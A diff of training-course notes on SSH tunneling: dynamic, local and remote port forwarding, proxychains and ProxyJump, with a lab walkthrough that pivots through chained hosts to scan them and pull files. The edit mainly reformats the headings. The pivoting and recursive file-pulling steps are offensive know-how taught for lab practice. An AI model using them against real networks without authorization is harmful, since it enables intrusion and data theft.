-Instructor Notes.
-
-
-
-4.5.2.1 Dynamic Port Forwarding to server
+---
+#### 4.5.2.1 Dynamic Port Forwarding to server
 
 
 dynamic1
@@ -1432,20 +991,13 @@ $ proxychains wget -r http://172.16.40.10
 $ proxychains wget -r ftp://172.16.40.10
 
 
-References:
-
-http://proxychains.net/
-
+References:  
+http://proxychains.net/  
 https://github.com/haad/proxychains
 
 
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.5.2.2 Dynamic Port Forwarding through a previously established port forward
+---
+#### 4.5.2.2 Dynamic Port Forwarding through a previously established port forward
 Dynamic port forwarding through a previously established port forward involves creating a nested SSH tunnel to extend the reach of dynamic port forwarding to a remote target accessible through an intermediate server. This approach allows you to securely tunnel your internet traffic through multiple layers of SSH tunnels.
 
 Create a Dynamic Port Forward through an already established Local Port Forward:
@@ -1482,16 +1034,8 @@ $ proxychains wget -r http://172.16.82.106
 $ proxychains wget -r ftp://172.16.82.106
 
 
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.5.3 Remote Port Forwarding
+---
+### 4.5.3 Remote Port Forwarding
 Remote port forwarding is a feature of SSH that allows you to securely expose a port on a remote server and forward incoming connections to that port to a local machine or another remote machine via the client that issued the command. This is useful for accessing services running on your local machine from a remote server or for providing access to services on a remote machine from your local network.
 
 Remote port forwarding is used to give access to a client’s machine from the point of view of the writer of the command. Remote port forwarding will open up a port on the remote machine and forward all traffic from that designated port through the pivot point of where the command was written.
@@ -1529,17 +1073,8 @@ ssh: This initiates an SSH connection from the client (localhost) to a remote se
 -T: This flag disables pseudo-terminal allocation. This means no interactive shell session will be opened on the remote server.
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.5.3.1 Remote Port Forwarding from localhost of client
+---
+#### 4.5.3.1 Remote Port Forwarding from localhost of client
 Remote port forwarding from the localhost of the client involves forwarding a port from the client’s localhost to a remote server. This allows incoming connections to the specified port on the client’s localhost to be forwarded to a port on the remote server, enabling access to services running on the client’s machine from the remote server.
 
 
@@ -1619,16 +1154,8 @@ $ firefox http://localhost:4480
 {Webpage of Blue_DMZ_Host-1}
 
 
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.5.3.2 Remote Port Forwarding to remote target via client
+---
+#### 4.5.3.2 Remote Port Forwarding to remote target via client
 Remote port forwarding to a remote target via a client involves forwarding a port from a remote server to another remote machine. This setup allows incoming connections to the specified port on the remote server to be forwarded to a port on the remote target machine, enabling access to services running on the remote target from the remote server.
 
 Remote port forwarding from the localhost of the client involves forwarding a port from the client’s localhost to a remote server. This allows incoming connections to the specified port on the client’s localhost to be forwarded to a port on the remote server, enabling access to services running on the client’s machine from the remote server.
@@ -1710,16 +1237,8 @@ $ firefox http://localhost:5580
 {Webpage of Blue_INT_DMZ_Host-1}
 
 
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.5.4 Combining Local and Remote Port Forwarding
+---
+### 4.5.4 Combining Local and Remote Port Forwarding
 Combining local and remote port forwarding with SSH allows you to create complex network configurations that suit various use cases. This combination enables you to establish tunnels between multiple hosts, providing flexibility in how you route and access network resources.
 
 If you require SSH access to a remote system that doesn’t allow SSH connections from external IP addresses, you’ll need to rely on an "insider" or an individual within the network to grant you access to their SSH port. This is commonly achieved through the utilization of different exploits.
@@ -1727,17 +1246,8 @@ If you require SSH access to a remote system that doesn’t allow SSH connection
 In this course we will not be using exploits to grant us access. To simulate this we will grant access to a system via telnet (TCP port 23). You will then telnet into the system and then create a remote (-R) port forward back to a system we do have SSH access to.
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.5.4.1 Bridging Local and Remote Port Forwarding
+---
+#### 4.5.4.1 Bridging Local and Remote Port Forwarding
 Bridging local and remote port forwarding involves combining these SSH tunneling techniques to create a comprehensive network configuration. This approach enables you to route traffic between multiple hosts efficiently.
 
 In a situation where a remote target past the pivot is only accessiable via telnet we will need to perform the following steps.
@@ -1833,38 +1343,20 @@ $ proxychains wget -r http://172.16.82.106
 $ proxychains wget -r ftp://172.16.82.106
 
 
-References:
-
-https://www.tunnelsup.com/how-to-create-ssh-tunnels/
-
-https://onedrive.live.com/view.aspx?resid=2F6F542CFFBDFABC!26133&ithint=file%2cxlsx&authkey=!AG_NBXEw-OZjqWE
-
-https://hackertarget.com/ssh-examples-tunnels/
-
-https://github.com/haad/proxychains
+References:  
+https://www.tunnelsup.com/how-to-create-ssh-tunnels/  
+https://onedrive.live.com/view.aspx?resid=2F6F542CFFBDFABC!26133&ithint=file%2cxlsx&authkey=!AG_NBXEw-OZjqWE  
+https://hackertarget.com/ssh-examples-tunnels/  
+https://github.com/haad/proxychains  
 
 
-
-Instructor Note
-Instructor Notes
-
-
-
-4.6 Perform SSH Practice
+---
+## 4.6 Perform SSH Practice
 In situations where you are familiar with the environment and the systems you will need to tunnel through, you can combine your separate tunnels into a one-liner. Other times it would make more sense to write multiple commands to simplify things for yourself. Here are some examples of how to put them into writing.
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes
-
-
-
-4.6.1 Scan first pivot
+---
+### 4.6.1 Scan first pivot
 Start
 
 tp1
@@ -1903,17 +1395,8 @@ telnet 10.50.x.x or telnet 10.50.x.x [port]
 ssh [username]@10.50.x.x or ssh [username]@10.50.x.x -p [port]
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes
-
-
-
-4.6.2 Enumerate first pivot
+---
+### 4.6.2 Enumerate first pivot
 First Pivot Internal Passive Recon
 
 tp3
@@ -1940,17 +1423,8 @@ To pull any files found:
 internet_host$ scp john@10.50.x.x:/usr/share/cctc/john.png .
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes
-
-
-
-4.6.3 Scan second pivot
+---
+### 4.6.3 Scan second pivot
 Second Pivot External Active Recon
 
 tp4
@@ -1990,17 +1464,8 @@ proxychains telnet 104.16.181.15 or proxychains telnet 104.16.181.15 [port]
 proxychains ssh [username]@104.16.181.15 or proxychains ssh [username]@104.16.181.15 -p [port]
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes
-
-
-
-4.6.4 Enumerate second pivot
+---
+### 4.6.4 Enumerate second pivot
 Second Pivot Internal Passive Recon
 
 tp5
@@ -2013,17 +1478,8 @@ To pull any files from Jack:
 internet_host$ proxychains scp jack@104.16.181.15:/usr/share/cctc/jack.png .
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes
-
-
-
-4.6.5 Scan third pivot
+---
+### 4.6.5 Scan third pivot
 Third Pivot External Active Recon
 
 tp6
@@ -2071,17 +1527,8 @@ proxychains ssh [username]@142.16.8.32 or proxychains ssh [username]@142.16.8.32
 Here we discover the host Bill (142.16.8.32) and it has SSH running on port 4567.
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes
-
-
-
-4.6.6 Enumerate third pivot
+---
+### 4.6.6 Enumerate third pivot
 Third Pivot Internal Passive Recon
 
 tp7
@@ -2094,17 +1541,8 @@ To pull any files from Bill:
 internet_host$ proxychains scp -P 4567 bill@142.16.8.32:/usr/share/cctc/bill.png .
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes
-
-
-
-4.6.7 Scan forth pivot
+---
+### 4.6.7 Scan forth pivot
 Forth Pivot External Active Recon
 
 tp8
@@ -2152,17 +1590,8 @@ proxychains ssh [username]@155.39.88.21 or proxychains ssh [username]@155.39.88.
 Here we discover the host Brian (155.39.88.21) and it does NOT seem to have an SSH port but it does have Telnet open on port 23.
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.6.8 Enumerate forth pivot
+---
+### 4.6.8 Enumerate forth pivot
 Forth Pivot Internal Passive Recon
 
 tp8
@@ -2175,17 +1604,8 @@ We are not able to extract any files thru our telnet connection. We need to dete
 DO NOT ESTABLISH A REMOTE SSH CONNECTION FROM A PROXYCHAINS TELNET SESSION. ONCE YOU KILL YOUR DYNAMIC TUNNEL YOU WILL LOOSE CONNECTION TO THIS SYSTEM AND YOUR REMOTE SSH WILL CLOSE.
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes
-
-
-
-4.6.9 Scan fifth pivot
+---
+### 4.6.9 Scan fifth pivot
 Fifth Pivot External Active Recon
 
 tp9
@@ -2248,17 +1668,8 @@ We use localhost because our proxy is Brian himself.
 Here we discover the host Bob (150.21.99.8) and it has SSH running on port 6789.
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes
-
-
-
-4.6.10 Enumerate fifth pivot
+---
+### 4.6.10 Enumerate fifth pivot
 Fifth Pivot Internal Passive Recon
 
 tp10
@@ -2271,17 +1682,8 @@ To pull any files from Bob:
 internet_host$ proxychains scp -P 6789 bob@150.21.99.8:/usr/share/cctc/bob.png .
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes
-
-
-
-4.6.11 Scan sixth pivot
+---
+### 4.6.11 Scan sixth pivot
 Sixth Pivot External Active Recon
 
 tp12
@@ -2329,17 +1731,8 @@ proxychains ssh [username]@201.10.101.11 or proxychains ssh [username]@201.10.10
 Here we discover the host Jill (201.10.101.11) and it does NOT seem to have an SSH port but it does have Telnet open on port 23.
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes
-
-
-
-4.6.12 Enumerate sixth pivot
+---
+### 4.6.12 Enumerate sixth pivot
 Sixth Pivot Internal Passive Recon
 
 tp13
@@ -2352,17 +1745,8 @@ We are not able to extract any files thru our telnet connection. We need to dete
 DO NOT ESTABLISH A REMOTE SSH CONNECTION FROM A PROXYCHAINS TELNET SESSION. ONCE YOU KILL YOUR DYNAMIC TUNNEL YOU WILL LOOSE CONNECTION TO THIS SYSTEM AND YOUR REMOTE SSH WILL CLOSE.
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes
-
-
-
-4.6.13 Scan seventh pivot
+---
+### 4.6.13 Scan seventh pivot
 Seventh Pivot External Active Recon
 
 tp14
@@ -2425,17 +1809,8 @@ We use localhost because our proxy is Jill herself.
 Here we discover the host espn (52.20.180.148) and it has no ssh or telnet service running.
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.7 SSH Proxy Jump
+---
+## 4.7 SSH Proxy Jump
 SSH ProxyJump, often referred to as "Jump Host" or "Bastion Host," is a feature in OpenSSH that simplifies SSH connections to remote hosts that are not directly accessible from the local network. It allows you to connect to a target host through an intermediate server (proxy or bastion host) in a single command, streamlining the process of accessing remote systems securely.
 
 Syntax
@@ -2502,18 +1877,11 @@ $ ssh student@localhost -p 1111
 Blue_Priv_Host-1~$
 
 
-References:
-
-https://www.tunnelsup.com/how-to-create-ssh-tunnels/
-
-https://hackertarget.com/ssh-examples-tunnels/
-
-https://onedrive.live.com/view.aspx?resid=2F6F542CFFBDFABC!26133&ithint=file%2cxlsx&authkey=!AG_NBXEw-OZjqWE
-
-https://www.trisul.org/blog/detecting-ssh-tunnels/
-
-https://posts.specterops.io/offensive-security-guide-to-ssh-tunnels-and-proxies-b525cbd4d4c6
-
-https://www.ssh.com/academy/ssh/tunneling/example
-
+References:  
+https://www.tunnelsup.com/how-to-create-ssh-tunnels/  
+https://hackertarget.com/ssh-examples-tunnels/  
+https://onedrive.live.com/view.aspx?resid=2F6F542CFFBDFABC!26133&ithint=file%2cxlsx&authkey=!AG_NBXEw-OZjqWE  
+https://www.trisul.org/blog/detecting-ssh-tunnels/  
+https://posts.specterops.io/offensive-security-guide-to-ssh-tunnels-and-proxies-b525cbd4d4c6  
+https://www.ssh.com/academy/ssh/tunneling/example  
 https://www.arridae.com/blogs/SSH-tunnelling.php
